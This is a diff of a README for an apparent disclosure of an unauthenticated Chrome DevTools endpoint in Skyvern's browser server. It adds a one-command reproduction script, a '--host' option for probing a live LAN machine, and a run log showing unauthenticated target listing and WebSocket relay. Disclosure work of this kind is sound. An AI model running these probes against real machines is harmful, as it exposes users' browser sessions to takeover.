@@ -13,6 +13,23 @@ stand-in Chrome, and answered on the machine's LAN address with no credential
 (see [Runtime proof](#runtime-proof)). The CLI wiring that leaves the key
 unset, and a real cookie read, remain code-verified only.
 
+## Quick start
+
+```bash
+git clone https://github.com/Teycir/skyvern-cve.git && cd skyvern-cve
+./reproduce_all.sh
+```
+
+That is the whole reproduction. It clones Skyvern, builds a virtualenv,
+runs the static checks and the runtime proof, and ends with
+`ALL POCS PASSED`. Nothing else to install, no arguments.
+
+For a live `skyvern browser serve` on another machine:
+
+```bash
+./reproduce_all.sh --host 192.168.1.20
+```
+
 ## Contents
 
 - [Contents](#contents)
@@ -141,20 +158,26 @@ On 2026-12-12 the real module was imported from the checkout and started with
 `api_key=None`, a stand-in Chrome CDP server, and port 19222:
 
 ```bash
-python3 -m venv /tmp/skyvenv && /tmp/skyvenv/bin/pip install -r pocs/requirements.txt
-/tmp/skyvenv/bin/python pocs/repro_bind_auth.py ~/Repos/skyvern-audit
+./reproduce_all.sh
 ```
 
 Output ([`evidence/poc_run.log`](evidence/poc_run.log)):
 
 ```text
 LAN address used as the attacker: 192.168.1.106
-started real UnifiedServer on port 19222 with api_key=None
-PASS 1: TCP connect to 192.168.1.106:19222 succeeded (socket is not loopback-only)
+started real UnifiedServer on port 33333 with api_key=None
+PASS 1: TCP connect to 192.168.1.106:33333 succeeded (socket is not loopback-only)
 PASS 2: GET /json/list -> 200 with no x-api-key, 1 target(s)
-        attacker gets: ws://192.168.1.106:19222/devtools/page/SKY-CDP-01-PAGE
+        attacker gets: ws://192.168.1.106:33333/devtools/page/SKY-CDP-01-PAGE
+2026-12-13 00:07:38 [info     ] CDP WebSocket connection request chrome_ws_url=ws://127.0.0.1:35193/devtools/page/SKY-CDP-01-PAGE client_host=192.168.1.106:33333 path=page/SKY-CDP-01-PAGE
+2026-12-13 00:07:38 [info     ] CDP WebSocket connected to Chrome path=page/SKY-CDP-01-PAGE
 PASS 3: /devtools WebSocket upgraded and relayed the CDP message, no auth
+note: listener cleanup timed out after 2s, which is expected with an open CDP socket
+2026-12-13 00:07:40 [warning  ] Unauthorized request: invalid or missing API key method=GET path=/json/list remote=192.168.1.106
 PASS 4: control — with api_key set, the same request gets 401
+        (with the key: 200)
+note: listener cleanup timed out after 2s, which is expected with an open CDP socket
+note: listener cleanup timed out after 2s, which is expected with an open CDP socket
 RESULT: 0 failure(s)
 RUNTIME PROOF: the real module serves CDP on the LAN with no credential
 ```
@@ -202,22 +225,26 @@ messages instead).
 ## Reproduce
 
 ```bash
-# 1. static check against any checkout (no server needed)
-git clone --depth 1 https://github.com/Skyvern-AI/skyvern.git /tmp/skyvern
-./reproduce_all.sh /tmp/skyvern
-
-# 2. runtime proof: the real module, stand-in Chrome, no Skyvern install
-python3 -m venv /tmp/skyvenv && /tmp/skyvenv/bin/pip install -r pocs/requirements.txt
-/tmp/skyvenv/bin/python pocs/repro_bind_auth.py /tmp/skyvern
-
-# 3. live check, victim machine
-pip install skyvern && skyvern browser serve        # no --api-key
-#    second machine on the same LAN:
-./reproduce_all.sh /tmp/skyvern --host <victim-ip>
+./reproduce_all.sh                       # everything, no arguments
+./reproduce_all.sh /path/to/skyvern      # reuse a checkout
+./reproduce_all.sh --host 192.168.1.20   # also probe a live serve
 ```
 
-Step 2 prints the target list and performs a WebSocket upgrade with no
-credential. It stops there; reading cookies is left to the maintainers.
+The runner does four things:
+
+1. uses `$SKYVERN_SRC`, a path you pass, or clones Skyvern into
+   `/tmp/skyvern-8527dea`;
+2. builds `.venv` and installs `pocs/requirements.txt` (aiohttp, httpx,
+   structlog);
+3. runs `pocs/check_source.py` (seven source facts) and
+   `pocs/repro_bind_auth.py` (the real module against a stand-in Chrome);
+4. with `--host`, runs `pocs/lan_cdp_probe.py` against a live
+   `skyvern browser serve`.
+
+The runtime step starts a server on an ephemeral port, connects over this
+machine's LAN address, prints the target list, upgrades a WebSocket, and
+repeats the request on a key-protected copy to get the 401 control. Reading
+cookies is left to the maintainers.
 
 ## Report metadata
 
